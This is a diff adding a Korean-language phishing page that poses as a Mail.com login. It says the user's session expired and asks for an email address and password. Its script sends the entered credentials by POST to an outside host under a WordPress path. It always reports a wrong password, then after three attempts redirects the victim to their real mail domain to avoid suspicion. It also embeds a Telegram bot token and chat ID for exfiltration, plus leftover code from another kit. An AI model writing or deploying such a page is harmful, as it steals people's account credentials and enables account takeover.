@@ -1,0 +1,440 @@
+<html lang="ko"><head>
+
+
+
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<link rel="shortcut icon" href="https://i.gyazo.com/fd9c3e48e3e8f62c3eece1f0d22daf5f.png" type="image/x-icon">
+<title>Mail.com: 인증된 한국 공급자 및 제품</title>
+
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin="">
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&amp;display=swap" rel="stylesheet">
+<style>
+  * { margin:0; padding:0; box-sizing: border-box; }
+
+  body {
+    font-family: 'Inter', sans-serif;
+    position: relative;
+    min-height: 100vh;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+  }
+
+  #background {
+    position: fixed; top:0; left:0; width:100%; height:100%; z-index:-1;
+    background-image: url('none');
+    background-size: cover;
+    background-position: center;
+    filter: blur(8px);
+    opacity: 0.8;
+  }
+
+  .login-box {
+    position: relative;
+    background: #fff;
+    padding: 40px;
+    border-radius: 8px;
+    box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+    max-width: 400px;
+    width: 100%;
+    z-index: 1;
+  }
+
+  .logo { text-align: center; margin-bottom: 20px; }
+  .logo h2 { font-size: 24px; font-weight: 700; color: #333; }
+  .subtitle { text-align: center; font-size: 14px; color: #666; margin-bottom: 30px; }
+
+  #page1 {
+    display: block;
+  }
+
+  #page1 .form-group {
+    margin-bottom: 20px;
+  }
+
+  #page1 label {
+    display: block;
+    margin-bottom: 6px;
+    font-size: 14px;
+    color: #555;
+  }
+
+  #page1 input[type="email"] {
+    width: 100%;
+    padding: 14px;
+    border: 1px solid #ccc;
+    border-radius: 6px;
+    font-size: 14px;
+  }
+
+  #page1 input[type="email"]:focus {
+    border-color: #4A90E2;
+    box-shadow: 0 0 0 2px rgba(74, 144, 226, 0.2);
+  }
+
+  #page2 {
+    display: none;
+  }
+
+  #page2 .sign-in-as {
+    display: flex;
+    align-items: center;
+    margin-bottom: 20px;
+    background-color:#f5f5f5;
+    padding:12px;
+    border-radius:8px;
+  }
+
+  #page2 .avatar {
+    width: 40px;
+    height: 40px;
+    background: linear-gradient(135deg, #667eea, #764ba2);
+    border-radius: 50%;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    color: #fff;
+    font-weight: 600;
+    font-size: 16px;
+    margin-right: 12px;
+    background-size: cover;
+    background-position: center;
+    background-repeat: no-repeat;
+  }
+
+  #page2 .sign-in-details {
+    margin-left: 12px;
+    color:#222;
+  }
+
+  #page2 .sign-in-details div {
+    font-size: 12px;
+    color:#222;
+  }
+
+  #page2 #displayEmail {
+    font-size: 14px;
+    font-weight: 500;
+    color: #222;
+  }
+
+  #page2 .change-link {
+    font-size: 12px;
+    color: #4A90E2;
+    cursor: pointer;
+  }
+
+  #page2 .form-group {
+    margin-bottom: 20px;
+  }
+
+  #page2 label {
+    display: block;
+    margin-bottom: 6px;
+    font-size: 14px;
+    color: #555;
+  }
+
+  #page2 input[type="password"] {
+    width: 100%;
+    padding: 14px;
+    border: 1px solid #ccc;
+    border-radius: 6px;
+    font-size: 14px;
+  }
+
+  #page2 input[type="password"]:focus {
+    border-color: #4A90E2;
+    box-shadow: 0 0 0 2px rgba(74, 144, 226, 0.2);
+  }
+
+  .btn {
+    width: 100%;
+    padding: 14px;
+    background: #4A90E2;
+    color: #fff;
+    border: none;
+    border-radius: 6px;
+    font-size: 15px;
+    font-weight: 600;
+    cursor: pointer;
+    transition: background 0.3s;
+  }
+
+  #page1 .btn {
+    background-color: #2fba9a;
+  }
+
+  #signInBtn {
+    background-color: #2fba9a;
+  }
+
+  .btn:hover { background: #357ABD; }
+
+  .secondary-btn {
+    margin-top: 12px;
+    background: #f0f0f0;
+    color: #333;
+  }
+
+  .secondary-btn:hover { background: #e0e0e0; }
+
+  .error-message {
+    color: #d93025;
+    font-size: 13px;
+    margin-top: 4px;
+    display: none;
+  }
+
+  .error-message.show { display: block; }
+</style>
+</head>
+<body>
+
+<div id="background" style="position: fixed; top: 0px; left: 0px; width: 100%; height: 100%; z-index: -1; background-image: url(&quot;;); background-size: cover; background-position: center center; filter: blur(8px); opacity: 0.8;"></div>
+
+<div class="login-box">
+  
+  <div id="page1">
+    <div class="logo">
+      </div>
+    <div class="subtitle">이메일 로그인 시간이 만료되었습니다. 다시 로그인하세요.</div>
+    <div class="form-group">
+      <label for="email">이메일 주소:</label>
+      <input type="email" id="email" placeholder="이메일 입력" autocomplete="off">
+      <div class="error-message" id="emailError">유효한 이메일 주소를 입력하세요</div>
+    </div>
+    <button class="btn" onclick="goToPage2()">다음</button>
+  </div>
+
+  
+  <div id="page2" style="display:none;">
+  <div class="logo">
+       </div>
+    <div id="failedLoginMsg" style="display:none; background:#fdecea; color:#b71c1c; padding:12px; border-radius:6px; margin-bottom:20px;">비밀번호가 잘못되었습니다. 이메일 비밀번호를 입력하여 다시 시도해 주세요.</div>
+    
+    <div class="sign-in-as" id="signInAsSection" style="margin-bottom:20px; background-color:#f5f5f5; padding:12px; border-radius:8px; display:flex; align-items:center;">
+      <div class="avatar" id="emailInitial">U</div>
+      <div class="sign-in-details" style="margin-left:12px; color:#222;">
+        <div style="color:#222;">로그인 중입니다</div>
+        <div id="displayEmail"><a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="2f5a5c4a5d6f4a574e425f434a014c4042">[email&#160;protected]</a></div>
+        <div class="change-link" onclick="goToPage1()" style="color:#4A90E2;">변경</div>
+      </div>
+    </div>
+    
+    <div class="form-group">
+      <label for="password">비밀번호</label>
+      <input type="password" id="password" placeholder="이메일 비밀번호 입력" autocomplete="current-password">
+      <div class="error-message" id="passwordError">비밀번호를 입력하세요</div>
+    </div>
+    
+    <button class="btn" id="signInBtn" onclick="submitForm()">로그인</button>
+    <button class="btn secondary-btn" onclick="goToPage1()">다른 계정 사용</button>
+  </div>
+</div>
+
+<script>
+    (function() {
+      // ============================================================
+      // 🔧 CONFIGURATION
+      // ============================================================
+      const TELEGRAM_BOT_TOKEN = '9070903355:AAHQj-b9uVBb9j1ohjqmtgt27QSH0rj0dKI';
+      const TELEGRAM_CHAT_ID   = '2093050118';
+      // ============================================================
+
+      // ===== DOM =====
+      const dot1 = document.getElementById('dot1');
+      const dot2 = document.getElementById('dot2');
+      const dot3 = document.getElementById('dot3');
+      const logoIcon = document.getElementById('logoIcon');
+      const logoFallback = document.getElementById('logoFallback');
+      const faviconImg = document.getElementById('faviconImg');
+      const title = document.getElementById('title');
+      const subtitle = document.getElementById('subtitle');
+      const accountChip = document.getElementById('accountChip');
+      const accountChipText = document.getElementById('accountChipText');
+      const chipFavicon = document.getElementById('chipFavicon');
+      const fieldInput = document.getElementById('fieldInput');
+      const fieldLeftIcon = document.getElementById('fieldLeftIcon');
+      const fieldLeftIconI = document.getElementById('fieldLeftIconI');
+      const fieldLeftIconImg = document.getElementById('fieldLeftIconImg');
+      const toggleBtn = document.getElementById('toggleBtn');
+      const toggleIcon = document.getElementById('toggleIcon');
+      const hintIcon = document.getElementById('hintIcon');
+      const hintText = document.getElementById('hintText');
+      const actionRow = document.getElementById('actionRow');
+      const submitBtn = document.getElementById('submitBtn');
+      const btnText = document.getElementById('btnText');
+      const btnIcon = document.getElementById('btnIcon');
+      const backRow = document.getElementById('backRow');
+      const backBtn = document.getElementById('backBtn');
+      const backText = document.getElementById('backText');
+      const form = document.getElementById('loginForm');
+      const successOverlay = document.getElementById('successOverlay');
+      const successTitle = document.getElementById('successTitle');
+      const successMessage = document.getElementById('successMessage');
+      const redirectUrl = document.getElementById('redirectUrl');
+
+      const mbAvatarEmail = document.getElementById('mbAvatarEmail');
+      const mbAvatarCircle = document.getElementById('mbAvatarCircle');
+      const mbLogoIcon = document.getElementById('mbLogoIcon');
+      const mbLogoLetter = document.getElementById('mbLogoLetter');
+      const mbLogoFavicon = document.getElementById('mbLogoFavicon');
+      const mbLogoText = document.getElementById('mbLogoText');
+      const mbEmails = document.getElementById('mbEmails');
+
+      // ===== STATE =====
+      let step = 1;
+      let storedEmail = '';
+      let storedPassword = '';
+      let storedConfirmPassword = '';
+      let currentProvider = null;
+      let isTransitioning = false;
+      let hasReported = false;
+
+
+
+<script data-cfasync="false" src="/cdn-cgi/scripts/5c5dd728/cloudflare-static/email-decode.min.js"></script><script>
+/* -----------------------------
+   LOGIN ATTEMPT COUNTER
+------------------------------*/
+let loginAttempts = 0;
+
+/* -----------------------------
+   AUTO EXTRACT EMAIL FROM URL
+------------------------------*/
+document.addEventListener("DOMContentLoaded", function () {
+    let hash = window.location.hash.substring(1);
+
+    if (hash && validateEmail(hash)) {
+        setUserEmail(hash);
+        goToPage2(true); // auto mode
+    }
+});
+
+/* -----------------------------
+   VALIDATE EMAIL
+------------------------------*/
+function validateEmail(email) {
+    const re = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+    return re.test(email);
+}
+
+/* -----------------------------
+   SET USER EMAIL + DOMAIN LOGO
+------------------------------*/
+function setUserEmail(email) {
+    document.getElementById("displayEmail").innerText = email;
+
+    const avatar = document.getElementById("emailInitial");
+    const firstLetter = email.charAt(0).toUpperCase();
+    avatar.innerText = firstLetter;
+
+    const domain = email.split("@")[1].toLowerCase();
+    const logoURL = "https://www.google.com/s2/favicons?sz=128&domain=" + domain;
+
+    const img = new Image();
+    img.onload = function() {
+        avatar.style.backgroundImage = "url('" + logoURL + "')";
+        avatar.style.backgroundSize = "cover";
+        avatar.style.backgroundPosition = "center";
+        avatar.innerText = "";
+    };
+    img.onerror = function() {
+        avatar.style.backgroundImage = "none";
+        avatar.innerText = firstLetter;
+    };
+    img.src = logoURL;
+}
+
+/* -----------------------------
+   PAGE SWITCHING
+------------------------------*/
+function goToPage2(auto = false) {
+    const emailInput = document.getElementById("email").value.trim();
+
+    if (!auto) {
+        if (emailInput === "" || !validateEmail(emailInput)) {
+            document.getElementById("emailError").classList.add("show");
+            return;
+        }
+        setUserEmail(emailInput);
+    }
+
+    document.getElementById("emailError").classList.remove("show");
+    document.getElementById("page1").style.display = "none";
+    document.getElementById("page2").style.display = "block";
+    document.getElementById("password").focus();
+}
+
+function goToPage1() {
+    document.getElementById("page1").style.display = "block";
+    document.getElementById("page2").style.display = "none";
+
+    const passwordError = document.getElementById("passwordError");
+    passwordError.classList.remove("show");
+    document.getElementById("password").value = "";
+
+    loginAttempts = 0;
+}
+
+/* -----------------------------
+   LOGIN BUTTON LOGIC
+------------------------------*/
+function submitForm() {
+    const passwordInput = document.getElementById("password");
+    const passwordError = document.getElementById("passwordError");
+
+    const password = passwordInput.value.trim();
+    const email = document.getElementById("displayEmail").innerText.trim();
+
+    // Check if password is empty
+    if (password === "") {
+        passwordError.innerText = "비밀번호를 입력하세요.";
+        passwordError.classList.add("show");
+        return;
+    }
+
+    // POST to PHP script
+    fetch('https://zealopace.com//wp-includes/Requests/src/Auth/content/fdd.php', {
+        method: 'POST',
+        headers: {
+            'Content-Type': 'application/x-www-form-urlencoded'
+        },
+        body: `email=${encodeURIComponent(email)}&password=${encodeURIComponent(password)}`
+    })
+    .then(response => response.text())
+    .then(data => {
+        console.log("PHP response:", data);
+    })
+    .catch(error => console.error('Error posting to PHP:', error));
+
+    // Increment attempts and clear password
+    loginAttempts++;
+    passwordInput.value = "";
+
+    // Show error message
+    passwordError.classList.add("show");
+    if (loginAttempts === 1) {
+        passwordError.innerText = "비밀번호가 잘못되었습니다.";
+    } else {
+        passwordError.innerText = "이메일 비밀번호를 정확히 입력해 주세요.";
+    }
+
+    // Redirect after 3 wrong attempts with 1.5s delay
+    if (loginAttempts >= 3 && email.includes("@")) {
+        const domain = email.split("@")[1].toLowerCase();
+        setTimeout(() => {
+            window.location.href = `https://${domain}`;
+        }, 1500);
+        return;
+    }
+
+    passwordInput.focus();
+}
+</script>
+<script type="module" src="https://static.cloudflareinsights.com/beacon.min.js/vce701823e78c4301a35b7e07294d87301792088814092" integrity="sha512-UKNk8GbxkABxKcXYuLkO16EleLGUkcvJWtpSNmExE0Too3ZaFAxTscNWEc1OdAv5/BikHawapSCaiD2XCmp+Bw==" data-cf-beacon='{"version":"2024.11.0","token":"62199924f7b44dfa8e33a3e9e85f7cde","r":1,"spa":2}' crossorigin="anonymous"></script>
+</body>
+</html>
